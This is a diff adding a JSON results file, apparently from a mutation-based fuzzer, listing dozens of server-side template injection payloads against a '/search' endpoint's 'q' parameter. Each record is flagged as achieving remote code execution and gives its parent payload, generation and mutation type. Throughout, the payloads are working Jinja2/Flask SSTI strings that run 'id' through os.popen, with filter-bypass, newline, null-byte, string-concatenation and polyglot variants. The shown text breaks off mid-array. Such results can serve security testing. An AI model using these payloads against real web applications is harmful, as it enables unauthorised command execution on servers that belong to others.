@@ -1,0 +1,1048 @@
+[
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775324170.25556
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775324171.087359
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775324172.610131
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775324173.446347
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775324174.9926589
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775324175.809103
+  },
+  {
+    "payload": "%0a{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 1,
+    "discovery_time": 1775324191.1163661
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 1,
+    "discovery_time": 1775324191.160565
+  },
+  {
+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 1,
+    "discovery_time": 1775324191.2074099
+  },
+  {
+    "payload": "%0d%0a{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 1,
+    "discovery_time": 1775324191.252666
+  },
+  {
+    "payload": "%e5%98%8a%e5%98%8d{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 1,
+    "discovery_time": 1775324192.793673
+  },
+  {
+    "payload": "%0a{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 1,
+    "discovery_time": 1775324192.84374
+  },
+  {
+    "payload": "\r\n{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 1,
+    "discovery_time": 1775324192.8918169
+  },
+  {
+    "payload": "{{lipsum.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "${7*7}",
+    "generation": 1,
+    "discovery_time": 1775324195.655787
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324198.815737
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324198.858825
+  },
+  {
+    "payload": "\r\n{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324199.296747
+  },
+  {
+    "payload": "%0d%0a{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324199.346739
+  },
+  {
+    "payload": "{{lipsum.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324199.7712681
+  },
+  {
+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324200.921846
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324200.9636748
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324201.011713
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['o'+'s'].popen('id').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "ssti_concat"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324201.062616
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324201.1076648
+  },
+  {
+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324201.159467
+  },
+  {
+    "payload": "%0d%0a{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_attr_swap"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324201.5854568
+  },
+  {
+    "payload": "%e5%98%8a%e5%98%8d{{config.__class__.__init__.__globals__['o'+'s'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_concat"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 2,
+    "discovery_time": 1775324201.641149
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('o'+'s').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_concat"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324204.016927
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_attr_swap"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324205.592073
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324206.4211898
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_attr_swap"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324206.469923
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324206.889629
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['o'+'s'].popen('id').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "ssti_concat"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324206.9389892
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['o\\\ns'].popen('id').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "concat_break"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324206.988702
+  },
+  {
+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}{{config}}'OR'1'='1",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass",
+      "polyglot"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324207.47177
+  },
+  {
+    "payload": "%0d%0a{{request.application.__globals__.__builtins__.__import__('o'+'s').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_concat"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324207.5184388
+  },
+  {
+    "payload": "%0d%0a{{request.application.__globals__.__builtins__.__import__('o'+'s').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_concat"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324207.5665762
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324207.968343
+  },
+  {
+    "payload": "%0a\r\n{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "newline_variant"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 3,
+    "discovery_time": 1775324208.808788
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('o'+'s').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_concat"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324209.6126049
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_attr_swap"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324211.086303
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_attr_swap"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324212.2328162
+  },
+  {
+    "payload": "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324212.2791018
+  },
+  {
+    "payload": "%0a{{config.__class__.__init__.__globals__['os'].popen('id').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "polyglot"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324212.3341188
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}';system('id')%00;//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "null_byte"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324212.383185
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324212.80204
+  },
+  {
+    "payload": "{{lipsum.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324213.5879738
+  },
+  {
+    "payload": "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324213.636533
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324213.685451
+  },
+  {
+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 4,
+    "discovery_time": 1775324214.467469
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324219.4172978
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324220.570984
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324220.616117
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324220.662046
+  },
+  {
+    "payload": "\n{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324220.711995
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324220.766561
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324221.1697862
+  },
+  {
+    "payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324221.984309
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}';system('id');//'{{7*7}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot",
+      "polyglot"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324222.036919
+  },
+  {
+    "payload": "{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__i\\\nmport__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass",
+      "concat_break"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324222.417077
+  },
+  {
+    "payload": "\n{{request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass",
+      "newline_variant"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324222.469679
+  },
+  {
+    "payload": "%0d%0a{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}';system('id');//",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "polyglot"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324222.518971
+  },
+  {
+    "payload": "%0d%0a{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_attr_swap"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 5,
+    "discovery_time": 1775324222.572911
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324225.592865
+  },
+  {
+    "payload": "%00{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "null_byte"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324227.005076
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324227.34608
+  },
+  {
+    "payload": "{%set x=lipsum|attr('__globals__')%}{{x['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ssti_filter_bypass"
+    ],
+    "parent_payload": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324227.391597
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant",
+      "ssti_class_traverse"
+    ],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 6,
+    "discovery_time": 1775324227.4421802
+  },
+  {
